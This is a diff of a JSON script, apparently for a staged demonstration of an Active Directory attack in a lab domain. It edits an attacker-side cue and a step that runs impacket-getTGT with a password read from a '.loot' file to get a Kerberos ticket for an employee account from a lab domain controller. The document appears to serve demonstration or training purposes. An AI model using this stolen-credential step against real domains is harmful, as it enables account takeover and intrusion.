@@ -13,13 +13,13 @@
   {
    "do": "cue",
    "label": "The quiet way",
-   "text": "The second password is an employee's. The domain answers its people, even from outside.",
+   "text": "The second password is an employee's. The domain answers him, even from this machine.",
    "side": "atk"
   },
   {
    "do": "run",
    "session": "kali",
-   "cmd": "cd ~/op && impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2",
+   "cmd": "impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2",
    "win": "kali - attacker console",
    "hold": 6,
    "timeout": 900,
